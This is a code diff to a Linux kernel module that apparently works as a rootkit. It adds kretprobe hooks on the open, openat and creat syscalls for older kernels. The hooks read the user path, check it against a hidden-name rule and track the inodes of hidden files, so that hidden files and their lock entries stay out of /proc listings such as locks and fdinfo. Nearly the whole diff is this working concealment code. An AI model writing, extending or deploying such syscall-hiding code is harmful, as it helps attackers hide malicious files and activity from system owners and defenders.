@@ -1525,6 +1525,87 @@ static notrace int hook_creat_arg1(struct pt_regs *regs)
         ? -ENOENT : 0;
 }
 
+/* O_CREAT inode tracking (<4.17): the >=4.17 ftrace wrappers call
+ * nch_ino_add_path after a successful hidden-name create, which is what
+ * feeds the locks_show/fdinfo hide slots (matrix6: the 3.10/4.4 cells
+ * leaked the hidden lock row because the kprobe tier never tracked
+ * O_CREAT inodes). user_path_at sleeps, so the kretprobe tier cannot
+ * resolve the path on return either. Instead: the pre-side entry handler
+ * copies the path into per-CPU memory (pagefault_disable, no sleep) and
+ * decides should_hide once; the return handler maps the fresh fd to the
+ * inode with a spinlock-only lookup and adds it. */
+struct nch_open_kret_data {
+    int flags;
+    unsigned char hide;
+};
+
+/* Shared decision helper: read the user path atomically and test the
+ * hidden-name predicate (same discipline as nch_k_path_blocked). */
+static notrace bool nch_open_kret_should_hide(const char __user *upath)
+{
+    char *buf;
+    long copied;
+
+    if (!upath)
+        return false;
+    buf = this_cpu_ptr(nch_open_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, upath, NCH_OPEN_BUF - 1);
+    pagefault_enable();
+    if (copied < 0 || copied == NCH_OPEN_BUF - 1)
+        return false;           /* fault or truncation: fail-open */
+    buf[copied] = '\0';
+    return should_hide_path_kern(buf);
+}
+
+static notrace int nch_open_add_entry(struct kretprobe_instance *ri,
+                                      struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    const char __user *path = (const char __user *)regs->di;
+    int flags = (int)regs->si;
+
+    d->flags = flags;
+    d->hide = ((flags & O_CREAT) &&
+               nch_open_kret_should_hide(path)) ? 1 : 0;
+    return 0;
+}
+
+static notrace int nch_openat_add_entry(struct kretprobe_instance *ri,
+                                        struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    const char __user *path = (const char __user *)regs->si;
+    int flags = (int)regs->dx;
+
+    d->flags = flags;
+    d->hide = ((flags & O_CREAT) &&
+               nch_open_kret_should_hide(path)) ? 1 : 0;
+    return 0;
+}
+
+static notrace int nch_creat_add_entry(struct kretprobe_instance *ri,
+                                       struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+
+    d->flags = O_CREAT;
+    d->hide = nch_open_kret_should_hide((const char __user *)regs->di)
+                  ? 1 : 0;
+    return 0;
+}
+
+static notrace int nch_open_add_ret(struct kretprobe_instance *ri,
+                                    struct pt_regs *regs)
+{
+    struct nch_open_kret_data *d = (struct nch_open_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+
+    if (d->hide && ret >= 0)
+        nch_hidden_ino_add_fd((int)ret);
+    return 0;
+}
+
 /* Second-tier path oracles (<4.17): link/statfs/chmod/chown/utime/chroot/
  * rmdir/symlink/mknod/mount/xattr/inotify/fanotify/name_to_handle/
  * open_by_handle all take a path and were only hooked on >=4.17, so on 4.4
@@ -1801,6 +1882,12 @@ static struct ftrace_hook hooks[] = {
     HOOK("sys_mknod",           kpf_mknod,           &kp_mknod),
     HOOK("sys_mknodat",         kpf_mknodat,         &kp_mknodat),
     HOOK("sys_symlink",         kpf_symlink,         &kp_symlink),
+    KHOOK_KRET("sys_open",     nch_open_add_entry,   nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
+    KHOOK_KRET("sys_openat",   nch_openat_add_entry, nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
+    KHOOK_KRET("sys_creat",    nch_creat_add_entry,  nch_open_add_ret,
+               sizeof(struct nch_open_kret_data)),
     KHOOK_KRET("sys_open_by_handle_at", kpf_obh_entry, kpf_obh_ret, 0),
     /* 4.4 ia32 compat wrappers */
     HOOK("compat_sys_newstat",  kpf_compat_newstat,  &kp_compat_newstat),
